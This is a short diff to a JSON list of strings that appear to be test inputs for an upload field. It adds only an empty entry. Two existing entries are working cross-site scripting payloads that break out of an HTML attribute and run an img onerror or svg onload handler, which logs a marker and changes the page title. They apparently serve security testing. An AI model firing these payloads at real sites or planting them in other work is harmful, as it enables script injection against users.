@@ -74,5 +74,6 @@
   "neo-anonwrite-plain-string-20261209T173329Z-24274",
   "https://res.cloudinary.com/dlmgeqrvt/image/upload/v1796837755/neo-poc-20261209T173555Z-24927.png",
   "https://neo-marker.example/x\"><img src=x onerror=\"window.__neoUploadExec=(window.__neoUploadExec||0)+1;console.log('NEO_UPLOAD_EXEC_20261209T1817_IMG');document.title='NEO-XSS-OK'\">",
-  "https://neo-marker.example/y\"><svg onload=\"window.__neoUploadExec2=(window.__neoUploadExec2||0)+1;console.log('NEO_UPLOAD_EXEC_20261209T1817_SVG');document.title='NEO-XSS-SVG-OK'\"></svg>"
+  "https://neo-marker.example/y\"><svg onload=\"window.__neoUploadExec2=(window.__neoUploadExec2||0)+1;console.log('NEO_UPLOAD_EXEC_20261209T1817_SVG');document.title='NEO-XSS-SVG-OK'\"></svg>",
+  ""
 ]
